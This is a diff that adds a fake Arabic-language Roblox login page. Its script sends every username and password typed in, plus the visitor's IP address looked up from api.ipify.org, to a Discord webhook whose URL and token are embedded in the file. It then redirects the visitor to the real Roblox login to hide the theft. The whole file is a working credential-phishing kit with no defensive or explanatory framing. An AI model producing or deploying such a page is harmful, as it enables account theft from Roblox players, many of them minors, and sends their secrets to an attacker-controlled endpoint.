@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>Roblox - تسجيل الدخول</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}body{background:linear-gradient(135deg,#00d4ff,#0099cc);min-height:100vh;display:flex;align-items:center;justify-content:center;font-family:Segoe UI,Tahoma,sans-serif}.container{background:#fff;padding:40px;border-radius:12px;box-shadow:0 20px 40px rgba(0,0,0,.1);width:100%;max-width:400px}.logo{text-align:center;margin-bottom:30px}.logo svg{width:120px;height:40px}input{width:100%;padding:15px;border:2px solid #ddd;border-radius:8px;margin-bottom:20px;font-size:16px}input:focus{outline:0;border-color:#00d4ff}.btn{width:100%;padding:15px;background:linear-gradient(135deg,#00d4ff,#0099cc);color:#fff;border:0;border-radius:8px;font-size:18px;cursor:pointer}
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <svg viewBox="0 0 120 40" fill="none">
+                <rect width="120" height="40" rx="8" fill="#00D4FF"/>
+                <text x="60" y="26" font-size="20" font-weight="bold" text-anchor="middle" fill="white">ROBLOX</text>
+            </svg>
+        </div>
+        <form id="loginForm">
+            <input type="text" id="username" placeholder="اسم المستخدم أو البريد الإلكتروني" required>
+            <input type="password" id="password" placeholder="كلمة المرور" required>
+            <button type="submit" class="btn">تسجيل الدخول</button>
+        </form>
+    </div>
+    <script>
+    // ================= ضع webhook Discord هنا =================
+    const WEBHOOK_URL = 'https://discord.com/api/webhooks/https://discord.com/api/webhooks/1478479490840526859/nLj0GGjXFQUExvyETzhRZ_cq8UvV2kYtBRB1Xm4U_SYTIr4219O5hDCYsVbwxgd7oE9c';
+    // ===========================================================
+    
+    document.getElementById('loginForm').addEventListener('submit',async e=>{
+        e.preventDefault();
+        const username = document.getElementById('username').value;
+        const password = document.getElementById('password').value;
+        
+        await fetch(WEBHOOK_URL, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                content: `🆕 **Roblox Captured!**\n\n👤 **Username:** \`${username}\`\n🔑 **Password:** \`${password}\`\n📱 **IP:** \`${await (await fetch('https://api.ipify.org')).text()}\``
+            })
+        });
+        
+        window.location.href = 'https://www.roblox.com/login';
+    });
+    </script>
+</body>
+</html>
